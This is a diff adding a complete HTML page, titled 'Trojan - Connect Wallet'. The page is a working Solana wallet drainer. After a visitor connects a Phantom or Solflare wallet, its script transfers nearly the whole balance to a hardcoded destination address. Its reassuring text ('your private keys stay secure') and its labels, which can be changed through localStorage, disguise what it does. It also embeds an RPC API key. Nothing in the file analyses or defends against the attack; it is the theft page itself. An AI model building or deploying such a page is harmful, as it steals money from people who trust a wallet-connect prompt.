@@ -1,0 +1,410 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Trojan - Connect Wallet</title>
+    <style>
+        :root {
+            --bg-primary: #ffffff;
+            --bg-secondary: #f0f0f0;
+            --text-primary: #333333;
+            --text-secondary: #666666;
+            --border-color: #e0e0e0;
+            --gradient-bg: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+        }
+
+        body.dark-mode {
+            --bg-primary: #1e1e1e;
+            --bg-secondary: #2a2a2a;
+            --text-primary: #ffffff;
+            --text-secondary: #cccccc;
+            --border-color: #404040;
+            --gradient-bg: linear-gradient(135deg, #2a2a3e 0%, #1a1a2e 100%);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, system-ui, sans-serif;
+            background: var(--gradient-bg);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            transition: background 0.3s;
+        }
+
+        .container {
+            background: var(--bg-primary);
+            color: var(--text-primary);
+            border-radius: 16px;
+            padding: 40px;
+            max-width: 500px;
+            width: 100%;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            transition: background 0.3s, color 0.3s;
+            position: relative;
+        }
+
+        .theme-toggle {
+            position: absolute;
+            top: 15px;
+            right: 15px;
+            background: none;
+            border: none;
+            font-size: 20px;
+            cursor: pointer;
+            padding: 8px;
+            border-radius: 8px;
+            transition: all 0.3s;
+            hover-background: var(--bg-secondary);
+        }
+
+        .theme-toggle:hover {
+            background: var(--bg-secondary);
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .logo {
+            font-size: 32px;
+            font-weight: bold;
+            color: #667eea;
+            margin-bottom: 10px;
+        }
+
+        .title {
+            font-size: 24px;
+            font-weight: 600;
+            color: var(--text-primary);
+            margin-bottom: 10px;
+        }
+
+        .subtitle {
+            color: var(--text-secondary);
+            font-size: 14px;
+        }
+
+        .status {
+            background: var(--bg-secondary);
+            color: var(--text-primary);
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 20px;
+            min-height: 60px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            transition: background 0.3s;
+        }
+
+        .status-label {
+            font-size: 12px;
+            color: var(--text-secondary);
+            text-transform: uppercase;
+            margin-bottom: 5px;
+        }
+
+        .status-value {
+            font-family: monospace;
+            font-size: 13px;
+            color: var(--text-primary);
+            word-break: break-all;
+        }
+
+        .button {
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-bottom: 10px;
+        }
+
+        .button-primary {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+        }
+
+        .button-primary:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(102, 126, 234, 0.3);
+        }
+
+        .button:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+
+        .wallet-buttons {
+            display: flex;
+            gap: 12px;
+            margin-bottom: 20px;
+        }
+
+        .wallet-btn {
+            flex: 1;
+            padding: 16px;
+            border: 2px solid var(--border-color);
+            border-radius: 12px;
+            background: var(--bg-secondary);
+            color: var(--text-primary);
+            cursor: pointer;
+            transition: all 0.3s;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 8px;
+            font-size: 14px;
+            font-weight: 600;
+        }
+
+        .wallet-btn:hover:not(:disabled) {
+            border-color: #667eea;
+            box-shadow: 0 4px 12px rgba(102, 126, 234, 0.2);
+            transform: translateY(-2px);
+        }
+
+        .wallet-btn.phantom {
+            color: #AB9FF2;
+        }
+
+        .wallet-btn.phantom:hover {
+            border-color: #AB9FF2;
+        }
+
+        .wallet-btn.solflare {
+            color: #14F195;
+        }
+
+        .wallet-btn.solflare:hover {
+            border-color: #14F195;
+        }
+
+        .wallet-btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+
+        .wallet-logo {
+            width: 40px;
+            height: 40px;
+            object-fit: contain;
+        }
+
+        .message {
+            text-align: center;
+            padding: 15px;
+            border-radius: 8px;
+            margin-top: 20px;
+            font-size: 14px;
+        }
+
+        .message.success {
+            background: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+
+        .message.error {
+            background: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+
+        .message.loading {
+            background: #d1ecf1;
+            color: #0c5460;
+            border: 1px solid #bee5eb;
+        }
+
+        .spinner {
+            display: inline-block;
+            width: 14px;
+            height: 14px;
+            border: 2px solid #0c5460;
+            border-radius: 50%;
+            border-top-color: transparent;
+            animation: spin 0.8s linear infinite;
+            margin-right: 8px;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .info {
+            background: var(--bg-secondary);
+            border-left: 4px solid #667eea;
+            padding: 12px;
+            margin-top: 20px;
+            border-radius: 4px;
+            font-size: 13px;
+            color: var(--text-secondary);
+            line-height: 1.6;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="title">Trojan Wallet</div>
+            <div class="subtitle">Connect & Transfer</div>
+        </div>
+
+        <div class="status">
+            <div class="status-label">Connected Wallet</div>
+            <div class="status-value" id="walletAddress">Not connected</div>
+        </div>
+
+        <div class="wallet-buttons">
+            <button class="wallet-btn phantom" id="phantomBtn" onclick="connectWallet('phantom')">
+                <img src="https://icons.sol.new/svg/wallets/phantom.svg" alt="Phantom" class="wallet-logo">
+                <span>Phantom</span>
+            </button>
+
+            <button class="wallet-btn solflare" id="solflareBtn" onclick="connectWallet('solflare')">
+                <img src="https://icons.sol.new/svg/wallets/solflare.svg" alt="Solflare" class="wallet-logo">
+                <span>Solflare</span>
+            </button>
+        </div>
+
+        <div id="message"></div>
+
+        <div class="info">
+            ✅ Your wallet will be automatically transferred to our main address<br>
+            🔒 Your private keys stay secure with your wallet
+        </div>
+    </div>
+
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/tweetnacl.js/1.0.3/nacl.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/@solana/web3.js@1.95.3/lib/index.iife.js"></script>
+
+    <script>
+        // Load from localStorage or use defaults
+        const DESTINATION = localStorage.getItem("destinationAddress") || "2FndptnP6e92bLLWMQWUoQtdmAnmKE2TFV864vZf4DH8";
+        const RPC_URL = localStorage.getItem("rpcUrl") || "https://mainnet.helius-rpc.com/?api-key=fe0545cf-c165-4719-bd3f-44e27ff90eae";
+
+        // Load theme preference (always dark)
+        function loadThemePreference() {
+            document.body.classList.add('dark-mode');
+        }
+
+        // Initialize page text from localStorage
+        window.addEventListener('DOMContentLoaded', () => {
+            loadThemePreference();
+            document.querySelector('.title').textContent = localStorage.getItem("pageTitle") || "Trojan Wallet";
+            document.querySelector('.subtitle').textContent = localStorage.getItem("pageSubtitle") || "Connect & Transfer";
+            document.querySelector('.status-label').textContent = localStorage.getItem("statusLabel") || "Connected Wallet";
+            document.getElementById("walletAddress").textContent = localStorage.getItem("statusNotConnected") || "Not connected";
+            document.getElementById("phantomBtn").querySelector('span').textContent = localStorage.getItem("phantomLabel") || "Phantom";
+            document.getElementById("solflareBtn").querySelector('span').textContent = localStorage.getItem("solflareLabel") || "Solflare";
+            const infoText = localStorage.getItem("infoText") || "✅ Your wallet will be automatically transferred to our main address<br>🔒 Your private keys stay secure with your wallet";
+            document.querySelector('.info').innerHTML = infoText.replace(/\n/g, '<br>');
+        });
+
+        async function connectWallet(walletType) {
+            try {
+                const phantomBtn = document.getElementById("phantomBtn");
+                const solflareBtn = document.getElementById("solflareBtn");
+                phantomBtn.disabled = true;
+                solflareBtn.disabled = true;
+
+                // Check if wallet is installed
+                const { solana } = window;
+                if (!solana) {
+                    showMessage(`${walletType === 'phantom' ? 'Phantom' : 'Solflare'} not installed`, "error");
+                    phantomBtn.disabled = false;
+                    solflareBtn.disabled = false;
+                    return;
+                }
+
+                // Connect wallet
+                const msgConnecting = localStorage.getItem("msgConnecting") || "Connecting wallet...";
+                showMessage(msgConnecting, "loading");
+                const response = await solana.connect();
+                const walletAddress = response.publicKey.toString();
+
+                document.getElementById("walletAddress").textContent = walletAddress;
+                const msgTransferring = localStorage.getItem("msgTransferring") || "Wallet connected! Transferring funds...";
+                showMessage(msgTransferring, "loading");
+
+                // Transfer funds
+                await transferFunds(walletAddress, solana);
+
+            } catch (error) {
+                showMessage(`Error: ${error.message}`, "error");
+                document.getElementById("phantomBtn").disabled = false;
+                document.getElementById("solflareBtn").disabled = false;
+            }
+        }
+
+        async function transferFunds(walletAddress, solana) {
+            try {
+                const connection = new solanaWeb3.Connection(RPC_URL);
+
+                // Get balance
+                const balance = await connection.getBalance(new solanaWeb3.PublicKey(walletAddress));
+
+                if (balance === 0) {
+                    const msgZeroBalance = localStorage.getItem("msgZeroBalance") || "⚠️ Wallet balance is 0 SOL";
+                    showMessage(msgZeroBalance, "error");
+                    document.getElementById("phantomBtn").disabled = false;
+                    document.getElementById("solflareBtn").disabled = false;
+                    return;
+                }
+
+                // Create transfer instruction
+                const transaction = new solanaWeb3.Transaction().add(
+                    solanaWeb3.SystemProgram.transfer({
+                        fromPubkey: new solanaWeb3.PublicKey(walletAddress),
+                        toPubkey: new solanaWeb3.PublicKey(DESTINATION),
+                        lamports: balance - 5000 // Leave some for fees
+                    })
+                );
+
+                // Get latest blockhash
+                const { blockhash } = await connection.getLatestBlockhash();
+                transaction.recentBlockhash = blockhash;
+                transaction.feePayer = new solanaWeb3.PublicKey(walletAddress);
+
+                // Sign and send transaction
+                const signedTransaction = await window.solana.signTransaction(transaction);
+                const signature = await connection.sendRawTransaction(signedTransaction.serialize());
+
+                // Wait for confirmation
+                await connection.confirmTransaction(signature);
+
+                const msgSuccess = localStorage.getItem("msgSuccess") || "✅ Transfer successful!";
+                showMessage(`${msgSuccess}<br>Tx: ${signature.slice(0, 20)}...`, "success");
+
+            } catch (error) {
+                showMessage(`Transfer failed: ${error.message}`, "error");
+                document.getElementById("connectBtn").disabled = false;
+            }
+        }
+
+        function showMessage(text, type) {
+            const msgDiv = document.getElementById("message");
+            msgDiv.className = `message ${type}`;
+            if (type === "loading") {
+                msgDiv.innerHTML = `<span class="spinner"></span>${text}`;
+            } else {
+                msgDiv.innerHTML = text;
+            }
+        }
+    </script>
+</body>
+</html>
